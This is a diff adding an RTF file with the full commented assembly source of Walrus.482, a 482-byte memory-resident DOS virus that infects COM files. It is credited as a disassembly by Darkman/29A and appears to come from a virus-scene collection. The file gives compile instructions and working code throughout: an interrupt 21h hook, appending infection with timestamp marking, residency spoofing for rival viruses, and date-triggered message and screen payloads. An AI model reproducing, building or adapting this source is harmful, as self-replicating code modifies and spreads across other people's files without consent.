@@ -1,0 +1,309 @@
+{\rtf1\ansi\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
+\par
+comment *\par
+                               Walrus.482           \'dc\'db\'db\'db\'db\'db\'dc \'dc\'db\'db\'db\'db\'db\'dc \'dc\'db\'db\'db\'db\'db\'dc\par
+                             Disassembly by         \'db\'db\'db \'db\'db\'db \'db\'db\'db \'db\'db\'db \'db\'db\'db \'db\'db\'db\par
+                              Darkman/29A            \'dc\'dc\'dc\'db\'db\'df \'df\'db\'db\'db\'db\'db\'db \'db\'db\'db\'db\'db\'db\'db\par
+                                                    \'db\'db\'db\'dc\'dc\'dc\'dc \'dc\'dc\'dc\'dc\'db\'db\'db \'db\'db\'db \'db\'db\'db\par
+                                                    \'db\'db\'db\'db\'db\'db\'db \'db\'db\'db\'db\'db\'db\'df \'db\'db\'db \'db\'db\'db\par
+\par
+  Walrus.482 is a 482 bytes resident appending COM virus. Infects files at\par
+  load and execute program. Walrus.482 has a non-destructive payload.\par
+\par
+  Compile Walrus.482 with Turbo Assembler v 5.0 by typing:\par
+    TASM /M WALRUS.ASM\par
+    TLINK /x WALRUS.OBJ\par
+    EXE2BIN WALRUS.EXE WALRUS.COM\par
+*\par
+\par
+.model tiny\par
+.code\par
+\par
+code_begin:\par
+\tab      db      11101001b\tab\tab  ; JMP imm16 (opcode 0e9h)\par
+\tab      dw\tab      (restore-virus_begin)\par
+virus_begin:\par
+origin_code  db      11001101b,00100000b,?\par
+restore:\par
+             mov     si,100h             ; SI = offset of beginning of code\par
+             push    si                  ; Save SI at stack\par
+\tab      db      10001001b,11110111b ; MOV DI,SI (opcode 89h,0f7h)\par
+             add     si,[si+01h]\tab  ; SI = delta offset\par
+             push    si                  ; Save SI at stack\par
+             movsb                       ; Move the original code to beginning\par
+             movsw                       ;  "    "     "      "   "      "\par
+\par
+             mov     ax,0c0deh           ; Walrus.482 function\par
+             int     21h\par
+\par
+             pop     si                  ; Load SI from stack\par
+             push    si                  ; Save SI at stack\par
+\par
+             cmp     ax,0dec0h           ; Already resident?\par
+             je      virus_exit          ; Equal? Jump to virus_exit\par
+\par
+             push    ds es               ; Save segments at stack\par
+\par
+             push    si                  ; Save SI at stack\par
+             mov     ax,3521h            ; Get interrupt vector 21h\par
+             int     21h\par
+             pop     si                  ; Load SI from stack\par
+\par
+             mov     word ptr [si+(int21_addr-virus_begin)],bx\par
+             mov     word ptr [si+(int21_addr-virus_begin)+02h],es\par
+\par
+             pop     es                  ; Load ES from stack\par
+             push    es                  ; Save ES at stack\par
+\par
+             mov     bx,0ffffh           ; BX = new size in paragraphs\par
+             mov     ah,4ah              ; Resize memoy block\par
+             int     21h\par
+\par
+             sub     bx,(data_end-virus_begin+0fh)/10h+01h\par
+             mov     ah,4ah              ; Resize memory block\par
+             int     21h\par
+\par
+             mov     bx,(data_end-virus_begin+0fh)/10h\par
+             mov     ah,48h              ; Allocate memory\par
+             int     21h\par
+\par
+             dec     ax                  ; AX = segment of current Memory C...\par
+             mov     es,ax               ; AX = segment of current Memory C...\par
+             inc     ax                  ; AX = segment of virus at top of ...\par
+             mov     es:[01h],ax         ; Store PSP segment of owner\par
+\par
+             mov     di,10h              ; DI = offset of virus at top of m...\par
+             mov     cx,(data_end-virus_begin)/02h\par
+             rep     movsw               ; Move virus to top of memory\par
+\par
+             mov     ds,ax               ; AX = segment of virus at top of ...\par
+             mov     dx,(int21_virus-virus_begin)\par
+             mov     ax,2521h            ; Set interrupt vector 21h\par
+             int     21h\par
+\par
+             pop     es ds               ; Load segments from stack\par
+virus_exit:\par
+             pop     si                  ; Load SI from stack\par
+\par
+             mov     ah,2ah              ; Get system date\par
+             int     21h\par
+\par
+             mov     ah,2ch              ; Get system time\par
+\par
+             cmp     al,05h              ; Friday?\par
+             jne     payload             ; Not equal? Jump to payload\par
+\par
+             int     21h\par
+             cmp     dh,02h              ; 2nd second?\par
+             ja      virus_exit_         ; Above? Jump to virus_exit_\par
+\par
+\tab      db\tab      10001101b,10010100b ; LEA DX,[SI+imm16]\par
+             dw      (christian_is-virus_begin)\par
+\par
+write_string proc    near                ; Write string ro standard output\par
+             mov     ah,09h              ; Write string ro standard output\par
+             int     21h\par
+virus_exit_:\par
+             ret                         ; Return\par
+             endp\par
+\par
+christian_is db      0ah,0dh,'/* CHRiSTiAN iS A GooN */',0ah,0dh,'$'\par
+jiree_hosan  db      0ah,0dh,'/* JiREE HoSAN */',0ah,0dh,'$'\par
+payload:\par
+             cmp     cx,7cah             ; 1994?\par
+             jne     payload_            ; Not equal? Jump to payload_\par
+             cmp     dh,0bh              ; November?\par
+             jne     payload_            ; Not equal? Jump to payload_\par
+\par
+             int     21h          \par
+\par
+             cmp     dh,01h              ; January?\par
+             ja      virus_exit_         ; Above? Jump to virus_exit_\par
+\par
+\tab      db\tab      10001101b,10010100b ; LEA DX,[SI+imm16]\par
+             dw      (jiree_hosan-virus_begin)\par
+\par
+             jmp     write_string\par
+\par
+             db      '/* May 19th */'\par
+payload_:\par
+             cmp     dx,513h             ; 19th of May?\par
+             jne     virus_exit_         ; Not equal? Jump to virus_exit_\par
+\par
+             mov     ax,13h              ; Set video mode\par
+             int     10h\par
+\par
+             mov     si,0a000h           ; SI = segment of graphic video RAM\par
+             mov     es,si               ; ES =    "    "     "      "    "\par
+             mov     si,0f000h           ; SI = segment of system ROM\par
+             mov     ds,si               ; DS =    "    "    "     "\par
+window_loop:\par
+vert_retrace:\par
+             mov     dx,3dah             ; DX = port of CGA status register...\par
+             in      al,dx               ; AL = CGA status register EGA/VGA...\par
+             and     al,00001000b        ; In vertical retrace?\par
+             jnz     vert_retrace        ; Not zero? Jump to vert_retrace\par
+vert_retrac_:\par
+             in      al,dx               ; AL = CGA status register EGA/VGA...\par
+             and     al,00001000b        ; In vertical retrace?\par
+             jz      vert_retrac_        ; Not zero? Jump to vert_retrac_\par
+\par
+             lodsw                       ; AX = two bytes of system ROM\par
+             mov     di,ax               ; DI = offset of upper left corner...\par
+\par
+             lodsb                       ; AL = one byte of system ROM\par
+             and     ax,0000000000011111b\par
+             add     al,30h              ; Add forty-eight to length of win...\par
+\tab      db      10001001b,11000001b ; MOV CX,AX (opcode 89h,0c1h)\par
+\par
+             lodsb                       ; AL = one byte of system ROM\par
+             and     al,00011111b\tab  ; AL = random number within thirty...\par
+             add     al,30h              ; Add forty-eight to height of win...\par
+             xchg    dx,ax               ; DX = height of window\par
+\par
+             lodsw                       ; AX = two bytes of system ROM\par
+store_window:\par
+             push    cx di               ; Save registers at stack\par
+             rep     stosb               ; Store window\par
+             pop     di cx               ; Load registers from stack\par
+\par
+             add     di,140h             ; DI = offset within window\par
+\par
+             dec     dx                  ; Decrease height of window\par
+             jnz     store_window        ; Not zero? Jump to store_window\par
+\par
+             jmp     window_loop\par
+\par
+virus_offset equ     word ptr $+01h      ; Offset of virus within infected ...\par
+infect_code  db      11101001b,?,?       ; JMP imm16 (opcode 0e9h)\par
+             db      '/* ANTi-VLAD CoDE */'\par
+\par
+int21_virus  proc    near                ; Interrupt 21h of Walrus.482\par
+             cmp     ax, 0cafeh          ; VLAD.1221 function?\par
+             jne     tst_republic        ; Not equal? Jump to tst_republic\par
+\par
+             mov     ax,0f00dh           ; Already resident\par
+\par
+             iret                        ; Interrupt return\par
+tst_republic:\par
+             cmp     ax,0feedh           ; VLAD.Republic.12xx function?\par
+             jne     tst_gt_spoof        ; Not equal? Jump to tst_gt_spoof\par
+\par
+             mov     ax,0fadeh           ; Already resident\par
+\par
+             iret                        ; Interrupt return\par
+tst_gt_spoof:\par
+             cmp     ax,3d76h            ; GT-Spoof.1131 function?\par
+             je      already_tsr         ; Equal? Jump to already_tsr\par
+             cmp     ax,51ffh            ; Ph33r.1xxx function?\par
+             je      already_tsr         ; Equal? Jump to already_tsr\par
+             cmp     ax,0c0deh           ; Walrus.482 function?\par
+             jne     tst_load_and        ; Not equal? Jump to tst_load_and\par
+already_tsr:\par
+             xchg    al,ah               ; Already resident\par
+\par
+             iret                        ; Interrupt return\par
+             endp\par
+             \par
+set_file_pos proc    near                ; Set current file position\par
+             cwd                         ; CX:DX = offset from origin of ne...\par
+\par
+set_file_att proc    near                ; Set file attributes\par
+             xor     cx,cx               ; CX = new file attributes\par
+             int     21h\par
+\par
+             ret                         ; Return\par
+             endp\par
+             endp\par
+             \par
+             db      '/* WALRUS */'\par
+tst_load_and:\par
+             cmp     ax,4b00h            ; Load and execute program?\par
+             push    ax bx               ; Save registers at stack\par
+\par
+             jne     int21_exit          ; Not equal? Jump to int21_exit\par
+\par
+             mov     ah,43h              ; Get file attributes\par
+             int     21h\par
+             jc      int21_exit          ; Error? Jump to int21_exit\par
+\par
+             mov     ax,4301h            ; Set file attributes\par
+             push    ax cx dx ds         ; Save registers at stack\par
+             call    set_file_att\par
+             jc      set_file_at_        ; Error? Jump to set_file_at_\par
+\par
+             mov     ax,3d02h            ; Open file (read/write)\par
+             int     21h\par
+             jc      set_file_at_        ; Error? Jump to set_file_at_\par
+             xchg    ax,bx               ; BX = file handle\par
+\par
+             mov     ax,5700h            ; Get file's date and time\par
+             int     21h\par
+             jc      close_file          ; Error? Jump to close_file\par
+\par
+             mov     ax,0000000000011111b\par
+             and     ax,cx               ; AX = seconds of file time\par
+             dec     ax                  ; Already infected?\par
+             jz      close_file          ; Zero? Jump to close_file\par
+\par
+             push    cx dx               ; Save registers at stack\par
+             mov     cx,03h              ; Read three bytes\par
+\par
+             push    cs                  ; Save CS at stack\par
+             pop     ds                  ; Load DS from stack (CS)\par
+\par
+             mov     ah,3fh              ; Read from file\par
+             cwd                         ; Zero DX\par
+             int     21h\par
+             jc      set_file_inf        ; Error? Jump to set_file_inf\par
+\par
+             xor     si,si               ; Zero SI\par
+             cmp     byte ptr [si],'M'   ; EXE signature?\par
+             je      set_file_inf        ; Equal? Jump to set_file_inf\par
+\par
+             mov     ax,4202h            ; Set current file position (EOF)\par
+             call    set_file_pos\par
+             mov     ds:[(virus_offset-virus_begin)],ax\par
+\par
+             mov     cx,(code_end-virus_begin)\par
+             mov     ah,40h              ; Write to file\par
+             cwd                         ; Zero DX\par
+             int     21h\par
+\par
+             mov     ax,4200h            ; Set current file position (SOF)\par
+             call    set_file_pos\par
+\par
+             mov     dx,(infect_code-virus_begin)\par
+             mov     cx,03h              ; Write three bytes\par
+             mov     ah,40h              ; Write to file\par
+             int     21h\par
+set_file_inf:\par
+             pop     dx ax               ; Load registers from stack\par
+             and     al,11100000b        ; AX = hours and minutes of file time\par
+             inc     ax                  ; Set infection mark (2 seconds)\par
+             xchg    ax,cx               ; CX = new time\par
+             mov     ax,5701h            ; Set file's date and time\par
+             int     21h\par
+close_file:\par
+             mov     ah,3eh              ; Close file\par
+             int     21h\par
+set_file_at_:\par
+             pop     ds dx cx ax         ; Load registers from stack\par
+\par
+             int     21h\par
+int21_exit:\par
+             pop     bx ax               ; Load registers from stack\par
+\par
+             db      11101010b           ; JMP imm32 (opcode 0eah)\par
+code_end:\par
+int21_addr   dd      ?                   ; Address of interrupt 21h\par
+data_end:\par
+first_genera:\par
+\par
+end          code_begin\par
+\par
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
+}
+ 
